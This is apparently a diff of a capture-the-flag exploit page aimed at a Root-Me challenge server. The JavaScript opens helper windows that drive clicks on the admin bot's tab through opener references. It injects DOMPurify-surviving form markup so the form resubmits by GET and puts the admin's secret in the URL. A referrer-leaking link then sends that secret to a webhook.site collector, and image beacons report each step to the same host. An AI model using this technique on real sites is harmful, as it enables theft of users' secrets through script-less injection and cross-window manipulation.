@@ -6,60 +6,58 @@
   var role = qs.get('role');
   var base = 'http://challenge01.root-me.org:58010';
   var beacon = 'https://webhook.site/27f6ad7b-1911-4772-ab1b-723414bfe140';
-  var here = location.pathname; // works for both root.html-style path and /explo/a.html
+  var here = location.pathname;
 
   function ping(tag) {
-    try { new Image().src = beacon + '?s=' + encodeURIComponent(tag) + '&t=' + Date.now(); } catch (e) {}
+    try { new Image().src = beacon + '/diag?s=' + encodeURIComponent(tag) + '&t=' + Date.now(); } catch (e) {}
   }
 
-  if (role === 'step1') {
-    // Toggle the admin's own isLink checkbox ON (via opener = tabA, once same-origin).
-    setTimeout(function () {
-      ping('step1-firing');
-      document.location = base + '/settings?edit=opener.editSecret.isLink.click';
-    }, 1000);
+  // ROUND 2 payload: injected a second time (automatically, via window.onload reading
+  // the "edit" param that WE smuggle through the GET form resubmission). It's an <a>
+  // tag with referrerpolicy=unsafe-url, so when clicked, the FULL current URL (which by
+  // then contains the admin's own secret as a query param, courtesy of the GET-method
+  // form override below) is sent as the Referer header to our webhook — leaking the text.
+  var round2 = "<a href='" + beacon + "/secretleak' referrerpolicy='unsafe-url' id='leakLink'>x</a>";
 
-  } else if (role === 'step2') {
-    // Submit the admin's own secret-edit form (persists isLink=true, keeps secret text unchanged).
-    setTimeout(function () {
-      ping('step2-firing');
-      document.location = base + '/settings?edit=opener.editSecret.submit';
-    }, 1700);
+  // ROUND 1 payload: injected via the /settings error handler (DOMPurify-sanitized, but
+  // our tags/attrs all survive: input[type,form,name,value], button[id,form,formmethod,type]).
+  // Adds a hidden "edit" field (carrying round2) and a submit button to the EXISTING
+  // editSecret form, overriding its method to GET so the form's real fields (including
+  // the real secret) land in the URL instead of a POST body.
+  var round1 = "<input type='hidden' form='editSecret' name='edit' value=\"" + round2 + "\">" +
+               "<button id='leakBtn' form='editSecret' formmethod='GET' type='submit'>x</button>";
 
-  } else if (role === 'step3') {
-    // Click the now-real secret <a> on /profile (opener = tabA, navigated there by ROOT at ~2.5s).
+  if (role === 'clickBtn') {
+    // Click the injected leakBtn on MAIN's page -> submits editSecret via GET,
+    // landing MAIN on a URL containing its own real secret + round2 as "edit".
     setTimeout(function () {
-      ping('step3-firing');
-      document.location = base +
-        '/settings?edit=opener.document.body.lastElementChild.lastElementChild.lastElementChild.click';
-    }, 3200);
+      ping('clickBtn-firing');
+      document.location = base + '/settings?edit=opener.leakBtn.click';
+    }, 900);
 
-  } else if (role === 'tabA') {
-    // This window will become the admin's authenticated tab.
-    // Open the three helper windows now, while still same-origin as ROOT (their opener becomes tabA).
-    ping('tabA-script-running');
-    window.open(here + '?role=step1', '_blank');
-    window.open(here + '?role=step2', '_blank');
-    window.open(here + '?role=step3', '_blank');
-    ping('tabA-helpers-opened');
-    // Do NOT navigate self here — ROOT drives tabA's navigations directly via its window reference,
-    // which works cross-origin and doesn't depend on tabA's own script surviving navigation.
+  } else if (role === 'clickLink') {
+    // Click the injected leakLink on MAIN's page (now present after MAIN's own
+    // GET-resubmission reloaded with round2 as "edit") -> navigates MAIN externally,
+    // Referer carries MAIN's current URL (with the real secret) to our webhook.
+    setTimeout(function () {
+      ping('clickLink-firing');
+      document.location = base + '/settings?edit=opener.leakLink.click';
+    }, 2100);
 
   } else {
-    // ROOT: never navigates itself. Opens tabA, then drives tabA's navigation timeline directly.
-    ping('root-loaded');
-    var tabA = window.open(here + '?role=tabA', '_blank');
-    ping('root-opened-tabA:' + (tabA ? 'ok' : 'blocked'));
+    // MAIN: the window the admin bot opens directly. Opens both helpers first
+    // (so their opener === MAIN), then makes its own one-and-only self-navigation
+    // to inject round1. After that it is purely reactive (driven by its own form
+    // submission), never needing further script of its own.
+    ping('main-loaded');
+    window.open(here + '?role=clickBtn', '_blank');
+    window.open(here + '?role=clickLink', '_blank');
+    ping('main-helpers-opened');
 
     setTimeout(function () {
-      ping('root-nav-tabA-to-settings');
-      if (tabA) { tabA.location = base + '/settings'; }
+      ping('main-injecting-round1');
+      document.location = base + '/settings?edit=' + encodeURIComponent(round1);
     }, 300);
-
-    setTimeout(function () {
-      ping('root-nav-tabA-to-profile');
-      if (tabA) { tabA.location = base + '/profile'; }
-    }, 2500);
   }
 </script>
 </body>
